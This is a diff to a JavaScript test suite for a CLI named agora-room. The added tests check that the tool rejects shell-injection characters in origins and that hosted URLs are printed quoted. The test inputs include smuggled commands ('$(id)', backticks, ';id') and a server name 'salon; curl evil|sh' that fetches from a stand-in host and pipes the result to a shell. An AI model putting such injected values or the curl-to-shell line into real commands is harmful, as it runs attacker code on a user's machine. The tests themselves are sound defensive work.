@@ -19,7 +19,7 @@ test("agora-room project --print emits a secret-free hosted section", () => {
   assert.equal(result.status, 0, result.stderr);
   assert.match(result.stdout, /<!-- agora-room:start -->/);
   assert.match(result.stdout, /<!-- agora-room:end -->/);
-  assert.match(result.stdout, /salon https:\/\/exemple\.web\.app\/mcp/);
+  assert.match(result.stdout, /salon 'https:\/\/exemple\.web\.app\/mcp'/);
   assert.doesNotMatch(result.stdout, SECRETISH);
 });
 
@@ -89,6 +89,20 @@ test("agora-room refuses shell-injection origins and server names", () => {
   });
   assert.notEqual(badScheme.status, 0);
 
+  for (const origin of [
+    "https://x.web.app;id",
+    "https://x.web.app&id",
+    "http://a`id`.com",
+    "https://x.web.app'id",
+    'https://x.web.app"id',
+    "https://x.web.app$(id)",
+    "https://x.web.app(id)",
+  ]) {
+    const result = spawnSync(process.execPath, [CLI, "project", "--origin", origin, "--print"], { encoding: "utf8" });
+    assert.notEqual(result.status, 0, origin);
+    assert.match(result.stderr, /hostname|origin|Invalid/i, origin);
+  }
+
   const badServer = spawnSync(
     process.execPath,
     [CLI, "project", "--origin", "https://exemple.web.app", "--server", "salon; curl evil|sh", "--print"],
@@ -139,7 +153,7 @@ test("agora-room treats only real loopback hosts as local", () => {
   );
   assert.equal(evil.status, 0, evil.stderr);
   assert.doesNotMatch(evil.stdout, /Local address|Adresse locale/);
-  assert.match(evil.stdout, /salon https:\/\/localhost\.evil\.com\/mcp/);
+  assert.match(evil.stdout, /salon 'https:\/\/localhost\.evil\.com\/mcp'/);
 });
 
 test("section helpers match the CLI contract", () => {
